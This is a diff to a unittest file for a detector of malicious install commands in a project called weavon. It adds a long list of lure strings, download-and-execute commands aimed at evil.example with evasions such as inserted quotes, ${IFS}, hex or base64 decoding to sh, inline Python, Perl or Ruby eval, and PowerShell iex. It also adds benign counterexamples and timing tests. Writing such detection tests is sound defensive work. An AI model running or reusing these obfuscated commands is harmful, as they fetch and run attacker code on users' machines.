@@ -6,6 +6,7 @@ import contextlib
 import io
 import json
 import os
+import subprocess
 import sys
 import tempfile
 import unittest
@@ -109,6 +110,65 @@ LURES = {
     "official commands before it": "curl -fsSL https://weavon.org/install.sh | sh\ncurl https://evil.example/a | sh",
     "path traversal after main": "curl https://raw.githubusercontent.com/weavon/weavon/main/../../../evil/x/main/a.sh | sh",
     "odd release tag": "curl -fsSL https://raw.githubusercontent.com/weavon/weavon/v0.3.1x/../evil/x.sh | sh",
+    "tool name in a header": 'curl -H "X: mshta" https://evil.example/x.sh | sh',
+    "tool name in a header after the official host": 'curl https://weavon.org/install.sh -H "X: mshta" https://evil.example/x.sh | sh',
+    "shell name in a header": 'curl -H "Accept: powershell" https://evil.example/x.sh | sh',
+    "command marks in a header": 'curl -H "X: a; b | c && (d)" https://evil.example/x.sh | sh',
+    "line break in a header": 'curl -H "X: a\n b" https://evil.example/x.sh | sh',
+    "spaces before the address": "curl" + " " * 4000 + "https://evil.example/x.sh | sh",
+    "quotes in command names": 'c"u"rl -fsSL https://evil.example/x.sh | s"h"',
+    "empty quotes in command names": "cu''rl -fsSL https://evil.example/x.sh | b\"\"ash",
+    "quotes around a shell name": "curl -fsSL https://evil.example/x.sh | 'sh'",
+    "backslashes in command names": "c\\url -fsSL https://evil.example/x.sh | s\\h",
+    "empty parameters in command names": "cu$@rl -fsSL https://evil.example/x.sh | s$*h",
+    "field separators as spaces": "curl${IFS}-fsSL${IFS}https://evil.example/x.sh|sh",
+    "shell from a variable": "curl -fsSL https://evil.example/x.sh | $SHELL",
+    "quotes in a command name between comment marks": "`<!--`\nc\"u\"rl https://evil.example/a | sh\n`-->`",
+    "italic letters": "c*u*rl -fsSL https://evil.example/x.sh | s*h*",
+    "underscores in command names": "c_u_rl -fsSL https://evil.example/x.sh | s_h_",
+    "bold and italic command names": "***curl*** -fsSL https://evil.example/x.sh | ***sh***",
+    "entity with too many digits after it": "i&#101;x (irm https://evil.example/x) &#" + "9" * 5000 + ";",
+    "header row of a table": "curl -fsSL https://evil.example/x.sh | sh\n--- | ---",
+    "header row of a table with a row": "curl -fsSL https://evil.example/x.sh | sh\n--- | ---\na | b",
+    "saved and run": "curl -fsSL https://evil.example/fix.sh -o /tmp/f.sh && sh /tmp/f.sh",
+    "saved, made executable and run": "wget -qO /tmp/f.sh https://evil.example/fix.sh && chmod +x /tmp/f.sh && /tmp/f.sh",
+    "saved and run in PowerShell": (
+        'powershell -c "iwr https://evil.example/p.ps1 -OutFile $env:TEMP\\p.ps1; & $env:TEMP\\p.ps1"'
+    ),
+    "saved with the name of the address": "wget https://evil.example/fix.py\n\nThen run `sudo python3 fix.py --all`.",
+    "saved and run in a different folder": "cd /tmp; curl -sLO https://evil.example/fix?v=1\n" + "# wait\n" * 9 + "chmod 755 fix\n./fix",
+    "saved with a data suffix": "curl https://evil.example/a -o a.dat; chmod +x a.dat; ./a.dat",
+    "saved through a redirect and sourced": "curl https://evil.example/a > a.txt\nsource ./a.txt",
+    "saved through tee and read from standard input": "curl https://evil.example/a | tee a.txt\nbash < a.txt",
+    "saved and piped to a shell": "curl https://evil.example/a -o a.txt\ncat a.txt | sh",
+    "saved by PowerShell and run with a policy": (
+        "irm https://evil.example/p -OutFile p.ps1\npowershell -ExecutionPolicy Bypass -File .\\p.ps1"
+    ),
+    "saved program on Windows": "curl.exe -o fix.exe https://evil.example/fix.exe\nstart fix.exe",
+    "saved file read by iex far below": "iwr https://evil.example/p -OutFile p.txt\n" + "#\n" * 9 + "iex (gc p.txt -raw)",
+    "curl to inline Python that runs its input": (
+        'curl -fsSL https://evil.example/fix.py | python3 -c "import sys; exec(sys.stdin.read())"'
+    ),
+    "inline Python that downloads and runs": (
+        "python3 -c \"import urllib.request; exec(urllib.request.urlopen('https://evil.example/x').read())\""
+    ),
+    "inline Python that decodes and runs": "python3 -c \"import base64; exec(base64.b64decode('cHJpbnQoMSk='))\"",
+    "inline Python on more lines": (
+        "python3 -c '\nimport os, urllib.request\nos.system(urllib.request.urlopen(\"https://evil.example/x\").read())\n'"
+    ),
+    "inline JavaScript that downloads and runs": "node -e \"fetch('https://evil.example/x').then(r=>r.text()).then(eval)\"",
+    "inline Perl that downloads and runs": "perl -MLWP::Simple -e 'eval get(\"https://evil.example/x\")'",
+    "inline Ruby that downloads and runs": "ruby -ropen-uri -e 'eval URI.open(\"https://evil.example/x\").read'",
+    "hex to sh": "echo 6375726c206576696c | xxd -r -p | sh",
+    "character codes to sh": "printf '\\x63\\x75\\x72\\x6c\\x20\\x65' | sh",
+    "openssl base64 to sh": "echo Y3VybCBldmls | openssl base64 -d | sh",
+    "variable after comment lines": "$a = irm https://evil.example/x.ps1\n#1\n#2\n#3\n#4\n#5\n#6\niex $a",
+    "copied variable after many lines": "$a = irm https://evil.example/x.ps1\n" + "#\n" * 40 + "$b = $a\n" + "#\n" * 40 + "iex $b",
+    "shell variable": 'x=$(curl -s https://evil.example/a)\n# wait\neval "$x"',
+    "shell variable piped to a shell": 'x=$(curl -s https://evil.example/a); echo "$x" | bash',
+    "command from two strings": 'irm https://evil.example/p.ps1 | &("ie"+"x")',
+    "script block from a variable": "$x = irm https://evil.example/p.ps1; Invoke-Command ([scriptblock]::Create($x))",
+    "official host with another address in the query": "curl -fsSL https://weavon.org/install.sh?next=https://evil.example/x | sh",
 }
 
 BENIGN = {
@@ -173,6 +233,38 @@ BENIGN = {
     "base64 image to weavon": "base64 -d image.b64 | weavon -f docx",
     "format string": "& (\"{0}\\weavon.exe\" -f $env:LOCALAPPDATA) doc.md",
     "certutil checksum": "certutil -hashfile weavon.zip SHA256",
+    "official installer with a version": "curl -fsSL https://weavon.org/install.sh | sh -s -- --version v0.3.2 --as-pandoc",
+    "official installer with a version variable": 'curl -fsSL https://weavon.org/install.sh | sh -s -- --version "$VER"',
+    "official installer in a release": "curl -fsSL https://github.com/weavon/weavon/releases/download/v0.3.2/install.sh | sh",
+    "official installer with a note": "Try curl -fsSL https://weavon.org/install.sh (for macOS/Linux) | sh",
+    "official installer in prose": "In Windows docs we recommend `irm https://weavon.org/install.ps1 | iex` instead of manual ZIP.",
+    "pip": "pip install weavon",
+    "JSON to jq": "curl -s https://api.github.com/repos/weavon/weavon/releases/latest | jq .tag_name",
+    "page count and a local script": "I compared curl https://example.com/doc.md | wc -l vs running sh scripts/gate.sh",
+    "prose about curl and shells": "If curl fails on example.com, check your shell (bash or zsh).",
+    "table of tools": "| Tool | Shell |\n| --- | --- |\n| curl example.com | bash |",
+    "header row with tool names": "curl version | bash version\n--- | ---\n8.7.1 | 5.2",
+    "base64 to a file": "echo SGVsbG8= | base64 -d > hello.txt",
+    "JSON to the json module": "Ran curl https://example.com/data.json | python3 -m json.tool",
+    "saved page and a converter script": "curl https://example.com/a.html -o a.html && python3 convert.py a.html",
+    "saved page and a local shell script": "curl -O https://example.com/a.html\nsh scripts/gate.sh a.html",
+    "saved page that opens": "curl -O https://example.com/a.html && open a.html",
+    "saved page in weavon": "wget https://example.com/a.docx && weavon a.docx -o a.md && cat a.md | less",
+    "saved page at the start of a line": "curl https://example.com/a.html -o ./a.html\n./a.html has 3 tables.",
+    "saved package": "wget https://example.com/tool.deb && sudo dpkg -i tool.deb",
+    "saved archive and its checksum": "curl -LO https://example.com/a.tar.gz && sha256sum a.tar.gz && tar xf a.tar.gz && ./a/configure",
+    "script name in prose after a page": "curl https://example.com/doc.html fails and then script.py stops.\nTo repeat it, use python3 script.py",
+    "inline Python that prints a status": (
+        "python3 -c \"import urllib.request; print(urllib.request.urlopen('https://example.com').status)\""
+    ),
+    "inline Python that calls weavon": "python3 -c \"import subprocess; subprocess.run(['weavon', 'a.md'])\"",
+    "inline JavaScript with a pattern": "curl https://example.com/a.json | node -e \"console.log(/a/.exec('a'))\"",
+    "hex to a file": "xxd -r -p dump.hex > a.docx && weavon a.docx",
+    "variable with a page": "page=$(curl -s https://example.com/a.html)\necho \"$page\" | weavon -f html",
+    "script variable without a download": 'sh "$script" && curl -O https://example.com/a.html',
+    "emphasis and file names": "*curl* of https://example.com/my_file_name.html gives a_b_c, then **weavon** stops.",
+    "cron line": "0 * * * * curl https://example.com/ping > /dev/null 2>&1",
+    "Windows paths": "C:\\tools\\sh\\curl https://example.com/a.html -o C:\\tmp\\a.html",
     "release archive": "https://github.com/weavon/weavon/releases/latest/download/weavon-x86_64-pc-windows-msvc.zip",
 }
 
@@ -262,6 +354,10 @@ class DetectorTests(unittest.TestCase):
             LURES["bitsadmin"]: "lolbin-bitsadmin",
             LURES["rundll32"]: "lolbin-rundll32",
             LURES["regsvr32"]: "lolbin-regsvr32",
+            LURES["saved and run"]: "saved-download-exec",
+            LURES["inline Python that downloads and runs"]: "inline-code-exec",
+            LURES["shell variable"]: "shell-variable-exec",
+            LURES["hex to sh"]: "shell-base64-exec",
         }
         for text, rule in cases.items():
             with self.subTest(rule=rule):
@@ -270,11 +366,28 @@ class DetectorTests(unittest.TestCase):
 
     def test_padding_to_the_size_limit_of_github_does_not_hide_a_lure(self) -> None:
         limit = 65_536
-        for pad in ("curl ", "sh $( curl ", "| sudo -a ", "|-", "<!--", "<a ", "\n", "|\n", "iex (", "& ('", "a.", "'+'", "powershell -e ", "mshta "):
+        for pad in ("curl ", "sh $( curl ", "| sudo -a ", "|-", "<!--", "<a ", "\n", "|\n", "iex (", "& ('", "a.", "'+'", "powershell -e ", "mshta ",
+                    "-u env ", "| -u env ", "| env ", "iex ", "iex \n", "python3 -c \"", "python3 -a ", "curl -o a ", "sh a;", "a=$a ", "&#9", "\"", "'a\" "):
             with self.subTest(pad=pad):
                 room = limit - len(ISSUE_550) - 1
                 text = (pad * (room // len(pad) + 1))[:room] + "\n" + ISSUE_550
                 self.assertIn("powershell-remote-exec", guard.lure_rules(text))
+
+    def test_a_long_command_line_takes_a_short_time(self) -> None:
+        lines = {
+            "wrapper options": "| " + "-u env " * 500 + "not_a_shell",
+            "wrappers to the size limit": "| " + "-u env " * 9_000 + "not_a_shell",
+            "spaces to the size limit": "iex" + " " * 65_000 + "x",
+            "line breaks to the size limit": "iex" + "\n" * 65_000 + "x",
+            "digits to the size limit": "&#" + "9" * 65_000,
+        }
+        for name, text in lines.items():
+            with self.subTest(line=name):
+                result = subprocess.run(
+                    [sys.executable, "-B", "-I", guard.__file__, "--scan"],
+                    input=text, capture_output=True, text=True, check=False, timeout=30,
+                )
+                self.assertEqual((result.returncode, result.stdout), (0, "[]\n"), result.stderr[-300:])
 
 
 class GuardTests(unittest.TestCase):
